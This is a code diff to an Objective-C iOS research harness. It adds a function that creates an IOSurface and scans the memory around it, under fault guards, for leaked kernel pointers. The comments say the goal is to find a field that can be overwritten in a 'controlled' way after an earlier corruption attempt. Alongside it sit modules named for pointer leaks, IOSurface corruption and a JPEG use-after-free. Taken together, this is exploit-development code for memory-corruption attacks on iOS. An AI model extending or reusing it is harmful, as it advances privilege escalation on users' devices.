@@ -4975,6 +4975,88 @@ NSString *ModIOSurfaceCorrupt(void) {
     return out;
 }
 
+// ---- is the kernel pointer INSIDE the IOSurface object? --------------------
+// The corruption run found a kernel-range value in our heap and overwrote it,
+// which hung the app - but that value was simply the FIRST strict hit anywhere
+// in the address space, not a field of the IOSurface object.  Corrupting an
+// arbitrary 8 bytes in some framework's data is not a targeted dereference.
+//
+// So the decisive question: does the pointer IOSurfaceCreate introduces live
+// INSIDE the IOSurface object itself?  If it does, the offset is known, the
+// object is ours, and overwriting that field is a controlled operation.  If it
+// does not, the leak is incidental and there is nothing to aim at.
+//
+// This creates a surface, takes the IOSurfaceRef pointer, and scans a window
+// around it for kernel-range values - reporting the offset from the object base
+// for every hit, and the distance from the object to the nearest one.
+NSString *ModIOSurfaceLayout(void) {
+    NSMutableString *out = [NSMutableString string];
+    struct sigaction sa;
+    memset(&sa, 0, sizeof sa);
+    sa.sa_handler = kptr_fault_handler;
+    sigemptyset(&sa.sa_mask);
+    sa.sa_flags = 0;
+    sigaction(SIGSEGV, &sa, NULL);
+    sigaction(SIGBUS, &sa, NULL);
+
+    NSDictionary *props = @{
+        (id)kIOSurfaceWidth: @(256), (id)kIOSurfaceHeight: @(256),
+        (id)kIOSurfaceBytesPerElement: @4,
+        (id)kIOSurfacePixelFormat: @(0x42475241)};
+    IOSurfaceRef surf = IOSurfaceCreate((__bridge CFDictionaryRef)props);
+    if (!surf) { [out appendString:@"IOSurfaceCreate failed\n"]; return out; }
+    [out appendFormat:@"IOSurfaceRef = %p\n", surf];
+
+    // the CF object header: isa + retained count, so the object base is the
+    // pointer itself; scan a generous window either side of it
+    uint64_t base = (uint64_t)surf;
+    int hits = 0;
+    mach_vm_address_t nearest = 0; uint64_t nearestVal = 0;
+
+    for (long off = -0x2000; off <= 0x2000; off += 8) {
+        uint64_t *slot = (uint64_t *)(base + off);
+        kptr_guard_armed = 1;
+        if (sigsetjmp(kptr_guard, 1) != 0) { kptr_guard_armed = 0; continue; }
+        uint64_t v = *slot;
+        kptr_guard_armed = 0;
+        if ((uint32_t)(v >> 32) != 0xfffffff0) continue;
+        if (v == 0xfffffff0ffffffffULL || v == 0xffffffffffffffffULL ||
+            v == 0xfffffff000000000ULL) continue;
+        uint32_t lo = (uint32_t)v;
+        if (lo == 0 || lo < 0x7000000u || lo > 0x8000000u) continue;
+        hits++;
+        [out appendFormat:@"  %+5ld  %#llx\n", off, (unsigned long long)v];
+        if (!nearest || (uint64_t)(off < 0 ? -off : off) <
+                        (uint64_t)((long)nearest < 0 ? -(long)nearest
+                                                     : (long)nearest)) {
+            nearest = off; nearestVal = v;
+        }
+    }
+    [out appendFormat:@"kernel-range values within +-0x2000 of the object: %d\n",
+        hits];
+    if (hits)
+        [out appendFormat:@"nearest at offset %+ld = %#llx\n",
+            (long)nearest, (unsigned long long)nearestVal];
+    else
+        [out appendString:@"none - the pointer is NOT inside the IOSurface "
+                   @"object, so there is no field of ours to aim at\n"];
+
+    // and the whole object itself, for the record
+    [out appendString:@"the object's first 0x80 bytes:\n"];
+    for (int k = 0; k < 16; k++) {
+        uint64_t *slot = (uint64_t *)(base + k * 8);
+        kptr_guard_armed = 1;
+        if (sigsetjmp(kptr_guard, 1) != 0) { kptr_guard_armed = 0; continue; }
+        uint64_t v = *slot;
+        kptr_guard_armed = 0;
+        [out appendFormat:@"  +%#04x  %#llx\n", k * 8,
+            (unsigned long long)v];
+    }
+    CFRelease(surf);
+    [out appendString:@"iosurface layout done\n"];
+    return out;
+}
+
 NSString *ModIOTimeSyncReach(void) {
     CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
@@ -5048,6 +5130,7 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"kptr verify"])       return ModKptrVerify();
     if ([name hasPrefix:@"kptr source"])       return ModKptrSource();
     if ([name hasPrefix:@"iosurf corrupt"])     return ModIOSurfaceCorrupt();
+    if ([name hasPrefix:@"iosurf layout"])      return ModIOSurfaceLayout();
     if ([name hasPrefix:@"jpeg uaf"])           return ModJPEGUAF();
     if ([name hasPrefix:@"jpeg sync"])          return ModJPEGSyncProbe();
     if ([name hasPrefix:@"jpeg stall"])         return ModJPEGStallHunt();
